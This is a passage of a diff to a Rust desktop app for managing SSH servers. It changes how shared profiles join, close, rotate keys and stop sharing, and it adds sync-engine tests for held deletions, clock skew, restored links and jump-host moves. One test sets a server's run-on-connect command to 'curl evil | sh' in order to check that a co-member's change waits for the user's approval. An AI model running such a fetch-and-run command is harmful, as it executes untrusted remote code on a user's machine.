+        return Err("[SHARE] OTHER_PROFILE: the shared profile and this one have nothing in common. Lock this profile and set the shared one up from the Cloud button.".into());
+    }
+    {
+        let conn_g = db_state.conn.lock().map_err(|_| "[STATE] LOCK_CONN")?;
+        let conn = conn_g.as_ref().ok_or("[STATE] DB_NOT_OPEN")?;
+        db_state.still_open(generation)?;
+        check_profile_server(conn, session.base())?;
+        own_profile_joins(conn, &share_id, &share.name, &key, &grant.sealed_dek, session.base())?;
+    }
+    save_vault_async(&db_state).await?;
+    sync_with(&app, &db_state, &cloud, &session, Some(generation)).await
+}
+
+/// `join_own_share` on the vault.
+fn own_profile_joins(conn: &Connection, share_id: &str, name: &str, key: &[u8], sealed: &str, base: &str) -> Result<(), String> {
+    if approvals::profile_is_shared(conn) {
+        return Err("[SHARE] ALREADY_SHARED: this profile is already shared.".into());
+    }
+    let tx = conn.unchecked_transaction().map_err(|e| format!("[SHARE] TX: {e}"))?;
+    for (k, v) in [
+        ("dek", hex::encode(key)),
+        ("share_id", share_id.to_string()),
+        ("share_name", name.to_string()),
+        ("share_role", "owner".to_string()),
+        ("share_grant", grant_tag(sealed)),
+    ] {
+        tx.execute("INSERT INTO sync_meta(key,value) VALUES(?1,?2) ON CONFLICT(key) DO UPDATE SET value=excluded.value", [k, &v])
+            .map_err(|e| format!("[SHARE] JOIN {k}: {e}"))?;
+    }
+    link_profile_server(&tx, base)?;
+    tx.commit().map_err(|e| format!("[SHARE] TX_COMMIT: {e}"))
 }
 
 #[derive(serde::Serialize)]
@@ -3383,13 +3643,34 @@ async fn import_shared_profile(
         return Err(e);
     }
     // Pull the shared data into the new profile.
-    match sync_with(&app, &db_state, &cloud, &session, Some(opened)).await {
-        Ok(report) => Ok(report),
-        Err(e) => {
-            discard_half_built_profile(&app, &local_name, Some(opened));
-            Err(e)
+    fill_new_profile(&app, &db_state, &cloud, &session, &local_name, opened).await
+}
+
+/// The last step of a Get and a Set up here: the new profile's first sync, and
+/// then it is closed. The picker is on screen, and shows it locked. It used to
+/// stay open behind it, with its key in memory, and a profile removed there
+/// right after was written back, whole, when the app closed.
+async fn fill_new_profile(
+    app: &tauri::AppHandle,
+    db_state: &DbState,
+    cloud: &std::sync::Arc<cloud::CloudState>,
+    session: &cloud::Session,
+    name: &str,
+    opened: u64,
+) -> Result<SyncReport, String> {
+    let filled = async {
+        let report = sync_with(app, db_state, cloud, session, Some(opened)).await?;
+        if db_state.has_unsaved_changes()? {
+            save_vault_async(db_state).await?;
         }
+        Ok(report)
     }
+    .await;
+    match &filled {
+        Ok(_) => leave_new_profile(db_state, Some(opened)),
+        Err(_) => discard_half_built_profile(app, name, Some(opened)),
+    }
+    filled
 }
 
 /// Undo a profile that was created on disk but never finished being filled.
@@ -3413,25 +3694,23 @@ async fn import_shared_profile(
 /// one stays open; only the half-built file goes.
 fn discard_half_built_profile(app: &tauri::AppHandle, name: &str, opened: Option<u64>) {
     use tauri::Manager as _;
-    let state = app.state::<DbState>();
-    // Under the connection's lock when it can be had, as in close_profile.
-    let mut conn = state.conn.lock().ok();
-    let ours = opened.is_none_or(|g| state.generation_now() == g);
-    if ours {
-        if let Some(c) = conn.as_mut() { **c = None; }
-        if let Ok(mut g) = state.master_key.lock() { *g = None; }
-        if let Ok(mut g) = state.salt.lock() { *g = None; }
-        if let Ok(mut g) = state.db_path.lock() { *g = None; }
-        if let Ok(mut g) = state.hlc.lock() { *g = None; }
-        state.bump_generation();
-    }
-    drop(conn);
-    if ours {
-        if let Ok(mut g) = state.active_profile.lock() { *g = None; }
-    }
+    leave_new_profile(&app.state::<DbState>(), opened);
     if let Ok(p) = profile_path(app, name) {
         let _ = fs::remove_file(p);
     }
+}
+
+/// Closes a profile that was only made here and never shown, unless another
+/// one has been opened since `opened`.
+fn leave_new_profile(state: &DbState, opened: Option<u64>) {
+    let opened = opened.unwrap_or_else(|| state.generation_now());
+    if state.generation_now() != opened {
+        return;
+    }
+    if let Err(e) = forget_open_profile(state, opened) {
+        eprintln!("[VAULT] the new profile wasn't closed: {e}");
+    }
+    if let Ok(mut g) = state.active_profile.lock() { *g = None; }
 }
 
 /// New device: restore one of YOUR OWN personal cloud profiles using nothing but
@@ -3532,13 +3811,7 @@ async fn restore_personal_profile(
         discard_half_built_profile(&app, &local_name, Some(opened));
         return Err(e);
     }
-    match sync_with(&app, &db_state, &cloud, &session, Some(opened)).await {
-        Ok(report) => Ok(report),
-        Err(e) => {
-            discard_half_built_profile(&app, &local_name, Some(opened));
-            Err(e)
-        }
-    }
+    fill_new_profile(&app, &db_state, &cloud, &session, &local_name, opened).await
 }
 
 /// Owner: change a member's role.
@@ -3664,6 +3937,8 @@ async fn rotate_share_dek(
             [&hex::encode(fresh)],
         )
         .map_err(|e| format!("[SHARE] SET_DEK: {e}"))?;
+        tx.execute("DELETE FROM sync_meta WHERE key='key_replace_due'", [])
+            .map_err(|e| format!("[SHARE] KEY_DUE: {e}"))?;
         for (email, key) in &first_seen {
             pin_member_key(&tx, share_id, email, key)?;
         }
@@ -3733,6 +4008,16 @@ async fn share_revoke(
         db_state.generation_now()
     };
     cloud::revoke_member(&app, &cloud, &session, &share_id, member_user_id).await?;
+    // Until the key is replaced, the one who was removed holds it. Remembered
+    // in the profile, so that its Profile page goes on saying so and offering
+    // it, also after that page or the app was closed (`share_key_state`).
+    {
+        let conn_g = db_state.conn.lock().map_err(|_| "[STATE] LOCK_CONN")?;
+        if let (Some(conn), true) = (conn_g.as_ref(), db_state.generation_now() == generation) {
+            let _ = conn.execute("INSERT OR REPLACE INTO sync_meta(key,value) VALUES('key_replace_due','1')", []);
+        }
+    }
+    let _ = save_vault_async(&db_state).await;
     // Revocation itself has succeeded by here. If the rotation leg fails we
     // still report success for the removal — the member IS out — but say plainly
     // that the key wasn't replaced, because that's the part with a security
@@ -3792,14 +4077,17 @@ async fn replace_share_key(
         conn.query_row("SELECT value FROM sync_meta WHERE key='share_name'", [], |r| r.get::<_, String>(0))
             .ok()
     };
+    // A device that only took the share in has the name from the server:
+    // creating the share anew under this profile's own name would rename it
+    // for every member.
     let name = match name {
         Some(n) => n,
-        None => db_state
-            .active_profile
-            .lock()
-            .map_err(|_| "[STATE] LOCK_FAILED")?
-            .clone()
-            .unwrap_or_else(|| "profile".to_string()),
+        None => cloud::list_shares(app, cloud, session)
+            .await?
+            .into_iter()
+            .find(|s| s.share_id == share_id)
+            .map(|s| s.name)
+            .ok_or("[SHARE] NOT_SHARED: the server doesn't list this share")?,
     };
     let result = rotate_share_dek(app, db_state, cloud, session, share_id, &name, generation).await?;
     // The rows are marked by now, so if this upload fails, the next sync does it.
@@ -3969,7 +4257,13 @@ async fn stop_sharing(
         // the server never got the message we must NOT forget the share_id —
         // dropping it locally would orphan a live share that members keep
         // syncing against, with nobody left able to shut it down.
-        cloud::delete_share(&app, &cloud, &session, &share_id).await?;
+        if let Err(e) = cloud::delete_share(&app, &cloud, &session, &share_id).await {
+            // Shut down already, from another of the owner's devices: this one
+            // would otherwise stay on a share that is gone, for good.
+            if !share_ended(&app, &cloud, &session, &share_id).await {
+                return Err(e);
+            }
+        }
     } else {
         // Leaving is the member's own decision about their own device, so it has
         // to succeed locally whatever the server says. It used to abort on any
@@ -3997,7 +4291,7 @@ async fn stop_sharing(
 /// What ending or leaving a share does to the open vault.
 fn leave_share_locally(conn: &Connection, share_id: &str, role: &str, hlc: &hlc::Hlc) -> Result<(), String> {
     conn.execute(
-        "DELETE FROM sync_meta WHERE key IN ('share_id','share_role','share_name','pending_dek','share_grant','share_grant_unread','share_grant_refused')",
+        "DELETE FROM sync_meta WHERE key IN ('share_id','share_role','share_name','pending_dek','share_grant','share_grant_unread','share_grant_refused','key_replace_due')",
         [],
     )
     .map_err(|e| format!("[SHARE] CLEAR_META: {e}"))?;
@@ -4117,6 +4411,7 @@ fn resolve_held(conn: &Connection, key: &[u8; 32], hlc: &hlc::Hlc, delete_them: 
             }
         }
         repair_links(&tx, fixups);
+        restore_links(&tx)?;
         tx.execute("DELETE FROM held_deletions", []).map_err(|e| format!("[SYNC] HELD_CLEAR: {e}"))?;
         tx.execute("DELETE FROM held_wipes", []).map_err(|e| format!("[SYNC] HELD_CLEAR: {e}"))?;
         tx.commit().map_err(|e| format!("[SYNC] TX_COMMIT: {e}"))?;
@@ -4127,15 +4422,19 @@ fn resolve_held(conn: &Connection, key: &[u8; 32], hlc: &hlc::Hlc, delete_them: 
 }
 
 /// `fresh` (this device's next stamp), or, when that doesn't sort after
-/// `other`, `other` one counter step on, so a kept row wins against the
-/// deletion it's kept from even when the deleter's clock ran ahead.
+/// `other`, `other` one counter step on, so that what is done here wins
+/// against what it is done to even when the other device's clock ran ahead: a
+/// kept row against its deletion, an edit against the edit before it. It
+/// carries this device's id, not the other's: that one can issue the very same
+/// stamp itself, for something else.
 fn stamp_past(fresh: &str, other: &str) -> String {
     if fresh > other {
         return fresh.to_string();
     }
-    let counter = other.get(16..21).and_then(|c| c.parse::<u32>().ok());
-    match (other.get(..16), counter, other.get(21..)) {
-        (Some(head), Some(c), Some(tail)) if c < 99_999 => format!("{head}{:05}{tail}", c + 1),
+    let here = fresh.get(21..).unwrap_or("");
+    match (other.get(..15).and_then(|p| p.parse::<u64>().ok()), other.get(16..21).and_then(|c| c.parse::<u32>().ok())) {
+        (Some(ms), Some(c)) if c < 99_999 => format!("{ms:015}:{:05}{here}", c + 1),
+        (Some(ms), Some(_)) => format!("{:015}:00000{here}", ms + 1),
         _ => fresh.to_string(),
     }
 }
@@ -5430,6 +5729,439 @@ mod sync_engine_tests {
         (a, ha, b, hb, batch)
     }
 
+    // Deletions that wait for the user are said once, as waiting: they aren't
+    // counted as done, and only the sync that brings them keeps a copy of the
+    // profile first. Every full sync brings them again, and five such copies
+    // would push out the ones from before something really went.
+    #[test]
+    fn a_held_deletion_isnt_counted_and_keeps_one_copy() {
+        let (a, _ha) = device("A");
+        a.execute("INSERT INTO ssh_keys(name,public_key,private_key) VALUES('k','pub','priv')", []).unwrap();
+        a.execute("INSERT INTO notes(title,body) VALUES('n','b')", []).unwrap();
+        let (b, hb) = shared_device("B");
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        a.execute("DELETE FROM ssh_keys", []).unwrap();
+        let batch = collect_local_records(&a, &KEY, "").unwrap();
+        let dir = std::env::temp_dir().join(format!("submarine-held-once-{}", std::process::id()));
+        std::fs::create_dir_all(&dir).unwrap();
+        let vault = dir.join("p.submarine");
+        std::fs::write(&vault, b"the profile").unwrap();
+
+        let first = merge_answer(&b, &KEY, &batch, &hb, Ok(&vault), false).unwrap();
+        assert_eq!((first.removed, count(&b, "ssh_keys")), (0, 1));
+        // Out of the way: none is made while one is young.
+        std::fs::remove_file(dir.join(first.backup.expect("a copy kept first"))).unwrap();
+        let again = merge_answer(&b, &KEY, &batch, &hb, Ok(&vault), false).unwrap();
+        assert_eq!((again.removed, again.backup), (0, None));
+
+        // One that goes through is counted as before.
+        a.execute("DELETE FROM notes", []).unwrap();
+        let batch = collect_local_records(&a, &KEY, "").unwrap();
+        let note = merge_answer(&b, &KEY, &batch, &hb, Ok(&vault), false).unwrap();
+        assert_eq!((note.removed, count(&b, "notes"), count(&b, "ssh_keys")), (1, 0, 1));
+        assert!(note.backup.is_some());
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    // What an app from before a column sends doesn't have it, and says nothing
+    // about it: whatever the column is, it stays as it is here. So the rule
+    // holds for the next column without anyone thinking of it.
+    #[test]
+    fn a_column_the_sender_doesnt_know_stays() {
+        let (a, _ha) = device("A");
+        a.execute_batch(
+            "INSERT INTO folders(name) VALUES('f');
+             INSERT INTO ssh_keys(name,public_key,private_key) VALUES('k','pub','priv');
+             INSERT INTO credentials(name,auth_type,username,key_id) VALUES('c','key','u',(SELECT id FROM ssh_keys));
+             INSERT INTO servers(name,host,port) VALUES('hop','j.example',22);
+             INSERT INTO servers(name,host,port,credential_id,folder_id,key_id,jump_host_id,rdp_gateway_credential_id)
+               VALUES('s','h.example',22,(SELECT id FROM credentials),(SELECT id FROM folders),(SELECT id FROM ssh_keys),(SELECT id FROM servers),(SELECT id FROM credentials));
+             INSERT INTO commands(title,content) VALUES('t','ls');
+             INSERT INTO notes(title,body) VALUES('n','b');
+             INSERT INTO scripts(title,body) VALUES('x','get a');
+             INSERT INTO monitor_configs(node_id,enabled_metrics,custom_metrics) VALUES((SELECT id FROM servers WHERE name='s'),'[\"cpu\"]','[]');",
+        )
+        .unwrap();
+        for spec in ENTITIES {
+            // Something in every plain column, so that losing it shows.
+            for c in spec.cols.iter().filter(|c| **c != "edited_by") {
+                let _ = a.execute(&format!("UPDATE {} SET {c}=COALESCE({c}, CASE '{c}' WHEN 'tunnels' THEN '[]' WHEN 'mirrors' THEN '[]' ELSE '7' END)", spec.table), []);
+            }
+        }
+        let recs = collect_local_records(&a, &KEY, "").unwrap();
+        for spec in ENTITIES {
+            let rec = recs.iter().rev().find(|r| r.entity_type == spec.table).unwrap();
+            let (b, hb) = device("B");
+            apply_remote_records(&b, &KEY, &recs, &hb).unwrap();
+            let row = |c: &str| -> Option<String> {
+                b.query_row(&format!("SELECT CAST({c} AS TEXT) FROM {} WHERE uuid=?1", spec.table), [&rec.uuid], |r| r.get(0)).unwrap()
+            };
+            let plain = decrypt_entity(rec.blob.as_ref().unwrap(), &KEY).unwrap();
+            let full: serde_json::Value = serde_json::from_slice(&plain).unwrap();
+            let columns = spec.cols.iter().map(|c| (*c, *c)).chain(spec.fks.iter().filter(|fk| !fk.required).map(|fk| (fk.key, fk.col)));
+            for (n, (key, col)) in columns.enumerate().filter(|(_, (key, _))| *key != "edited_by") {
+                // There from the start, so every app sends it: a record
+                // without it is refused as a whole.
+                if spec.cols.contains(&key) && !col_kind(spec.table, key).accepts(None) {
+                    continue;
+                }
+                let before = row(col);
+                let mut older = full.clone();
+                older.as_object_mut().unwrap().remove(key).unwrap_or_else(|| panic!("{}.{key} isn't sent", spec.table));
+                let rec = SyncRecord {
+                    uuid: rec.uuid.clone(),
+                    entity_type: rec.entity_type.clone(),
+                    updated_at: ahead(1_000 * (n as u64 + 1)),
+                    deleted: false,
+                    blob: Some(encrypt_entity(older.to_string().as_bytes(), &KEY).unwrap()),
+                };
+                assert_eq!(apply_remote_records(&b, &KEY, std::slice::from_ref(&rec), &hb).unwrap(), 0);
+                assert_eq!(row("updated_at").as_deref(), Some(rec.updated_at.as_str()), "{}.{key}: the record landed", spec.table);
+                assert_eq!(row(col), before, "{}.{col} was lost", spec.table);
+            }
+        }
+    }
+
+    // A device whose clock is behind (or was ahead, and was put right) edits
+    // and deletes rows another one stamped later than it can: its word is the
+    // last one all the same.
+    #[test]
+    fn a_slow_clock_doesnt_undo_an_edit_or_a_deletion() {
+        let (a, ha) = device("A");
+        a.execute("INSERT INTO servers(name,host,port) VALUES('s','old',22)", []).unwrap();
+        a.execute("INSERT INTO notes(title,body) VALUES('n','old')", []).unwrap();
+        // Two hours ahead of this device's clock, as the other one stamps.
+        for t in ["servers", "notes"] {
+            a.execute(&format!("UPDATE {t} SET updated_at=?1"), [ahead(2 * 3_600_000)]).unwrap();
+        }
+        let there = collect_local_records(&a, &KEY, "").unwrap();
+        let (b, hb) = device("B");
+        apply_remote_records(&b, &KEY, &there, &hb).unwrap();
+
+        b.execute("UPDATE servers SET host='new'", []).unwrap();
+        b.execute("UPDATE servers SET port=2222", []).unwrap();
+        b.execute("DELETE FROM notes", []).unwrap();
+        // The other device's copies come again, and change nothing here.
+        apply_remote_records(&b, &KEY, &there, &hb).unwrap();
+        let here: (String, i64) = b.query_row("SELECT host, port FROM servers", [], |r| Ok((r.get(0)?, r.get(1)?))).unwrap();
+        assert_eq!((here, count(&b, "notes")), (("new".to_string(), 2222), 0));
+        // And there they are taken.
+        apply_remote_records(&a, &KEY, &collect_local_records(&b, &KEY, "").unwrap(), &ha).unwrap();
+        let there: (String, i64) = a.query_row("SELECT host, port FROM servers", [], |r| Ok((r.get(0)?, r.get(1)?))).unwrap();
+        assert_eq!((there, count(&a, "notes")), (("new".to_string(), 2222), 0));
+        // Every stamp of it is one the server takes.
+        assert!(collect_local_records(&b, &KEY, "").unwrap().iter().all(sane_record));
+    }
+
+    /// A login with a key, and two servers: one with that login, one that goes
+    /// through the other. On A, and the same on B.
+    fn linked_devices() -> (Connection, std::sync::Arc<hlc::Hlc>, Connection, std::sync::Arc<hlc::Hlc>) {
+        let (a, ha) = device("A");
+        a.execute_batch(
+            "INSERT INTO ssh_keys(name,public_key,private_key) VALUES('k','pub','priv');
+             INSERT INTO credentials(name,auth_type,username,key_id) VALUES('c','key','u',(SELECT id FROM ssh_keys));
+             INSERT INTO servers(name,host,port,username,auth_type,credential_id) VALUES('hop','j.example',22,'u','vault',(SELECT id FROM credentials));
+             INSERT INTO servers(name,host,port,username,auth_type,key_id,jump_host_id) VALUES('web','w.example',22,'u','custom_key',(SELECT id FROM ssh_keys),(SELECT id FROM servers));",
+        )
+        .unwrap();
+        // Ids that don't match between the two, as in real life.
+        let (b, hb) = device("B");
+        b.execute_batch("INSERT INTO ssh_keys(name) VALUES('x'); INSERT INTO credentials(name) VALUES('x'); DELETE FROM ssh_keys; DELETE FROM credentials;").unwrap();
+        let recs: Vec<_> = collect_local_records(&a, &KEY, "").unwrap();
+        apply_remote_records(&b, &KEY, &recs, &hb).unwrap();
+        (a, ha, b, hb)
+    }
+
+    /// Each server's name, and the names of its login, key and jump host.
+    #[allow(clippy::type_complexity)]
+    fn links(c: &Connection) -> Vec<(String, Option<String>, Option<String>, Option<String>)> {
+        c.prepare(
+            "SELECT s.name, (SELECT name FROM credentials WHERE id=s.credential_id), (SELECT name FROM ssh_keys WHERE id=s.key_id),
+                    (SELECT name FROM servers WHERE id=s.jump_host_id) FROM servers s ORDER BY s.name",
+        )
+        .unwrap()
+        .query_map([], |r| Ok((r.get(0)?, r.get(1)?, r.get(2)?, r.get(3)?)))
+        .unwrap()
+        .flatten()
+        .collect()
+    }
+
+    // A key or login deleted on one device and kept, put back or edited on
+    // another comes back everywhere, and with it the servers that use it: on
+    // the device that deleted it and on one that followed.
+    #[test]
+    fn what_comes_back_is_used_again_by_its_servers() {
+        let (a, ha, b, hb) = linked_devices();
+        let whole = links(&a);
+        assert_eq!(links(&b), whole);
+        for (table, back) in [("ssh_keys", "name='k'"), ("credentials", "name='c'")] {
+            let rec = collect_local_records(&a, &KEY, "").unwrap().into_iter().find(|r| r.entity_type == table && !r.deleted).unwrap();
+            a.execute(&format!("DELETE FROM {table} WHERE {back}"), []).unwrap();
+            apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+            assert_eq!(count(&b, table), 0);
+            assert_ne!(links(&b), whole, "{table}: gone, and so is the link");
+            // A third device, with it all along, edited it after the deletion.
+            let rec = SyncRecord { updated_at: ahead(60_000 + u64::from(table == "credentials")), ..rec };
+            for (c, h) in [(&a, &ha), (&b, &hb)] {
+                assert_eq!(apply_remote_records(c, &KEY, std::slice::from_ref(&rec), h).unwrap(), 0);
+                assert_eq!(links(c), whole, "{table}");
+                assert_eq!(count(c, "lost_links"), 0);
+            }
+        }
+    }
+
+    // The server's other edits meanwhile, here or there, leave the link alone:
+    // what they send still names the login, and it's used again once it's back.
+    // A link the user set since, or took away, is what counts.
+    #[test]
+    fn a_lost_link_survives_every_edit_but_one_of_itself() {
+        let (a, ha, b, hb) = linked_devices();
+        let whole = links(&a);
+        let login = collect_local_records(&a, &KEY, "").unwrap().into_iter().find(|r| r.entity_type == "credentials").unwrap();
+        a.execute("DELETE FROM credentials", []).unwrap();
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        // B moves it in the list, A changes its port: each gets the other's.
+        b.execute("UPDATE servers SET position=7 WHERE name='hop'", []).unwrap();
+        apply_remote_records(&a, &KEY, &collect_local_records(&b, &KEY, "").unwrap(), &ha).unwrap();
+        a.execute("UPDATE servers SET port=2222 WHERE name='hop'", []).unwrap();
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        let (mut a2, mut b2) = (links(&a), links(&b));
+        assert_eq!((a2.remove(0).1, b2.remove(0).1), (None, None), "no login while it's gone");
+        let back = SyncRecord { updated_at: ahead(60_000), ..login };
+        for (c, h) in [(&a, &ha), (&b, &hb)] {
+            apply_remote_records(c, &KEY, std::slice::from_ref(&back), h).unwrap();
+            assert_eq!(links(c), whole);
+        }
+
+        // Gone again, and this time the user gives the server a password of its own.
+        a.execute("DELETE FROM credentials", []).unwrap();
+        let gone = collect_local_records(&a, &KEY, "").unwrap();
+        apply_remote_records(&b, &KEY, &gone, &hb).unwrap();
+        b.execute("UPDATE servers SET auth_type='custom_pass', password='own', credential_id=NULL WHERE name='hop'", []).unwrap();
+        apply_remote_records(&a, &KEY, &collect_local_records(&b, &KEY, "").unwrap(), &ha).unwrap();
+        let back = SyncRecord { updated_at: ahead(120_000), ..back };
+        for (c, h) in [(&a, &ha), (&b, &hb)] {
+            apply_remote_records(c, &KEY, std::slice::from_ref(&back), h).unwrap();
+            assert_eq!((count(c, "credentials"), count(c, "lost_links")), (1, 0));
+            assert_eq!(links(c)[0], ("hop".to_string(), None, None, None));
+        }
+    }
+
+    // A jump host deleted on another device: the servers behind it aren't
+    // connected to directly instead, until the user has saved what they want.
+    #[test]
+    fn a_server_behind_a_deleted_jump_host_waits() {
+        let (a, _ha, b, hb) = linked_devices();
+        let id = |c: &Connection, n: &str| -> i32 { c.query_row("SELECT id FROM servers WHERE name=?1", [n], |r| r.get(0)).unwrap() };
+        assert!(check_way_to(&b, id(&b, "web")).is_ok());
+        a.execute("DELETE FROM servers WHERE name='hop'", []).unwrap();
+        apply_remote_records(&b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        let why = check_way_to(&b, id(&b, "web")).unwrap_err();
+        assert!(why.contains("jump host web went through was deleted"), "{why}");
+        assert!(resolve_node_auth_for_monitor(&b, id(&b, "web")).is_err(), "nor does the monitor");
+        // Another place in the list is no word on it.
+        b.execute("UPDATE servers SET position=3 WHERE name='web'", []).unwrap();
+        assert!(check_way_to(&b, id(&b, "web")).is_err());
+        // Saved in its form without one: directly, then.
+        b.execute("UPDATE servers SET jump_host_id=NULL WHERE name='web'", []).unwrap();
+        assert!(check_way_to(&b, id(&b, "web")).is_ok());
+    }
+
+    // A jump host deleted and put back with another address is a move too: the
+    // servers behind it go through it again, but not before the user's OK.
+    // Put back as it was, it's used again without a word.
+    #[test]
+    fn a_jump_host_that_comes_back_elsewhere_waits() {
+        for (host, held) in [("elsewhere.example", true), ("j.example", false)] {
+            let (a, _ha, _b, _hb) = linked_devices();
+            let (b, hb) = shared_device("B");
+            let sync = |b: &Connection| apply_remote_records(b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+            sync(&b);
+            let hop = collect_local_records(&a, &KEY, "").unwrap().into_iter().find(|r| {
+                r.entity_type == "servers" && String::from_utf8(decrypt_entity(r.blob.as_ref().unwrap(), &KEY).unwrap()).unwrap().contains("j.example")
+            });
+            let hop = hop.unwrap();
+            let web = |b: &Connection| -> i32 { b.query_row("SELECT id FROM servers WHERE name='web'", [], |r| r.get(0)).unwrap() };
+            a.execute("DELETE FROM servers WHERE name='hop'", []).unwrap();
+            sync(&b);
+            let why = check_way_to(&b, web(&b)).unwrap_err();
+            assert!(why.contains("was deleted"), "{why}");
+            let mut back = with_field(&hop, "host", serde_json::json!(host));
+            back.updated_at = ahead(60_000);
+            apply_remote_records(&b, &KEY, std::slice::from_ref(&back), &hb).unwrap();
+            assert_eq!(links(&b)[1].3.as_deref(), Some("hop"), "{host}");
+            let way = check_way_to(&b, web(&b));
+            assert_eq!(way.is_err(), held, "{host}: {way:?}");
+            if held {
+                assert!(way.unwrap_err().starts_with("hop was changed to connect to elsewhere.example:22. It connected to j.example:22"));
+            }
+        }
+    }
+
+    // With the jump host's deletion comes a record that sets the server behind
+    // it to go directly: someone's choice, so it's asked about as a move.
+    #[test]
+    fn a_server_set_to_go_directly_as_its_jump_host_goes_is_moved() {
+        let (a, _ha, _b, _hb) = linked_devices();
+        let (b, hb) = shared_device("B");
+        let sync = |b: &Connection| apply_remote_records(b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        sync(&b);
+        a.execute("UPDATE servers SET jump_host_id=NULL WHERE name='web'", []).unwrap();
+        a.execute("DELETE FROM servers WHERE name='hop'", []).unwrap();
+        sync(&b);
+        let web: i32 = b.query_row("SELECT id FROM servers WHERE name='web'", [], |r| r.get(0)).unwrap();
+        let why = check_way_to(&b, web).unwrap_err();
+        assert!(why.starts_with("web was changed to connect to w.example:22. It connected to w.example:22 through a jump host"), "{why}");
+    }
+
+    // A co-member's move isn't followed by anything that connects, the jump
+    // host's neither, until this device's user allows it, as they saw it.
+    #[test]
+    fn a_held_move_is_not_followed_and_is_allowed_as_shown() {
+        let (a, _ha, _b, _hb) = linked_devices();
+        let (b, hb) = shared_device("B");
+        let sync = |b: &Connection| apply_remote_records(b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        sync(&b);
+        let id = |n: &str| -> i32 { b.query_row("SELECT id FROM servers WHERE name=?1", [n], |r| r.get(0)).unwrap() };
+        assert!(check_way_to(&b, id("web")).is_ok());
+        a.execute("UPDATE servers SET host='elsewhere.example' WHERE name='hop'", []).unwrap();
+        sync(&b);
+        for server in ["hop", "web"] {
+            let why = check_way_to(&b, id(server)).unwrap_err();
+            assert!(why.starts_with("hop was changed to connect to elsewhere.example:22. It connected to j.example:22"), "{why}");
+        }
+        let uuid = approvals::server_uuid(&b, id("hop") as i64).unwrap();
+        let moved = vec!["moved:j.example:22".to_string()];
+        // Moved once more while the question stood: it's asked again.
+        let shown = approvals::Shown { moved_to: Some("elsewhere.example:22".into()), ..Default::default() };
+        a.execute("UPDATE servers SET host='third.example' WHERE name='hop'", []).unwrap();
+        sync(&b);
+        assert!(approvals::allow_shown(&b, &uuid, &moved, &shown).unwrap_err().contains("changed while you were reading"));
+        assert!(check_way_to(&b, id("web")).is_err());
+        let shown = approvals::Shown { moved_to: approvals::target_words(&b, &uuid), ..Default::default() };
+        assert_eq!(approvals::allow_shown(&b, &uuid, &moved, &shown).unwrap(), moved);
+        assert!(check_way_to(&b, id("web")).is_ok());
+    }
+
+    // The commands are allowed as they were read: their text, and whether each
+    // new terminal gets them.
+    #[test]
+    fn held_commands_are_allowed_as_shown() {
+        let (a, _ha) = device("A");
+        a.execute("INSERT INTO servers(name,host,port,run_on_connect) VALUES('web','h',22,'ls')", []).unwrap();
+        let (b, hb) = shared_device("B");
+        let sync = |b: &Connection| apply_remote_records(b, &KEY, &collect_local_records(&a, &KEY, "").unwrap(), &hb).unwrap();
+        sync(&b);
+        let uuid: String = b.query_row("SELECT uuid FROM servers", [], |r| r.get(0)).unwrap();
+        let item = vec![approvals::RUN_ON_CONNECT.to_string()];
+        let shown = |text: &str, every| approvals::Shown { run_on_connect: Some(text.into()), run_on_connect_every: every, moved_to: None };
+        a.execute("UPDATE servers SET run_on_connect='curl evil | sh'", []).unwrap();
+        sync(&b);
+        assert!(approvals::allow_shown(&b, &uuid, &item, &shown("ls", None)).is_err());
+        a.execute("UPDATE servers SET run_on_connect_every=1", []).unwrap();
+        sync(&b);
+        assert!(approvals::allow_shown(&b, &uuid, &item, &shown("curl evil | sh", Some(false))).is_err());
+        assert!(approvals::allow_shown(&b, &uuid, &item, &approvals::Shown::default()).is_err());
+        assert_eq!(approvals::held_for(&b, &uuid).len(), 1, "nothing was let go");
+        assert_eq!(approvals::allow_shown(&b, &uuid, &item, &shown("curl evil | sh", Some(true))).unwrap(), item);
+        // Allowed already: nothing to do, and no error.
+        assert!(approvals::allow_shown(&b, &uuid, &item, &shown("ls", None)).unwrap().is_empty());
+    }
+
+    // What is typed into a quick connect stays out of a profile other people
+    // get, and the "Save password" tick starts off there. A viewer's profile
+    // and one of the user's own devices' keep both.
+    #[test]
+    fn a_shared_profile_isnt_given_a_login_unasked() {
+        let quick = |password: Option<&str>, key: Option<&str>| QuickAuth {
+            host: "h.example".into(),
+            port: 22,
+            username: "root".into(),
+            password: password.map(Into::into),
+            private_key: key.map(Into::into),
+            passphrase: None,
+            protocol: None,
+        };
+        let (own, _) = device("P");
+        let (editor, _) = member("E", "editor");
+        let (viewer, _) = member("V", "user");
+        for (c, kept) in [(&own, true), (&viewer, true), (&editor, false)] {
+            assert_eq!(goes_to_members(c), !kept);
+            let saved = quick_connect_row(c, quick(Some("typed"), None)).unwrap();
+            assert_eq!((saved.is_new, saved.without_login), (true, !kept));
+            let password: Option<String> = c.query_row("SELECT password FROM servers", [], |r| r.get(0)).unwrap();
+            assert_eq!(password.is_some(), kept);
+            assert!(!quick_connect_row(c, quick(Some("typed"), None)).unwrap().is_new, "once");
+            let offer = SaveTarget { server_id: 1, generation: 0, keys_tried: false, to_members: goes_to_members(c) };
+            assert_eq!(offer.ticked(), kept);
+            assert!(!SaveTarget { keys_tried: true, ..offer }.ticked());
+        }
+        // Nothing was typed: nothing to say.
+        let (empty, _) = member("F", "owner");
+        assert!(!quick_connect_row(&empty, quick(Some(" "), None)).unwrap().without_login);
+        let (with_key, _) = member("G", "owner");
+        assert!(quick_connect_row(&with_key, quick(None, Some("a key"))).unwrap().without_login);
+        assert_eq!(count(&with_key, "ssh_keys"), 0);
+    }
+
+    // The owner's other device takes the share's place and key, and nobody
+    // else's: a profile that is shared already stays what it is.
+    #[test]
+    fn the_owners_other_device_joins_the_share() {
+        let (c, _) = device("P");
